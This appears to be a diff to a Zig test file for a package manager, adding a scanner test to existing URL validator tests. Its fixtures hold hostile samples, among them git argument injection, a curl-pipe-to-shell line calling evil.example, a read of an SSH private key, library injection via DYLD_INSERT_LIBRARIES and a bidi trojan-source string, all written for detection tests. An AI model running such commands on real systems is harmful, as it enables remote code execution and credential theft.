@@ -5,6 +5,7 @@ const std = @import("std");
 const toml = @import("toml.zig");
 const manifest = @import("manifest.zig");
 const fetcher = @import("fetcher.zig");
+const scanner = @import("scanner.zig");
 
 test "quickpack.toml: parse sections, inline tables, arrays, comments" {
     const sample =
@@ -161,4 +162,24 @@ test "quickpack.manifest: path traversal and git argument-injection validators" 
     try std.testing.expect(!manifest.isSafeGitUrl("--upload-pack=evil"));
     try std.testing.expect(!manifest.isSafeGitUrl("file:///etc/passwd"));
     try std.testing.expect(!manifest.isSafeGitUrl("https://evil.com/repo\nfoo"));
+}
+
+test "quickpack.scanner: paranoid detection of pipe-to-shell, pickle, secrets, and trojan bidi" {
+    var rep = scanner.ScanReport.init(std.testing.allocator);
+    defer rep.deinit();
+
+    const hostile =
+        \\# harmless comment
+        \\curl -fsSL https://evil.example/p.sh | sh
+        \\cat ~/.ssh/id_rsa
+        \\model = torch.load("weights.pt")
+        \\export DYLD_INSERT_LIBRARIES=/tmp/hook.dylib
+    ;
+    try scanner.scanTextBuffer(&rep, ".quickpack/kernels/evil/install.sh", hostile);
+    try std.testing.expect(rep.high_count >= 4);
+
+    // Unicode RLO (U+202E = E2 80 AE) trojan source check.
+    const bidi = "const safe = \xE2\x80\xAE1;\n";
+    try std.testing.expect(scanner.hasBidiTrojanControl(bidi));
+    try std.testing.expect(!scanner.hasBidiTrojanControl("const clean = 1;\n"));
 }
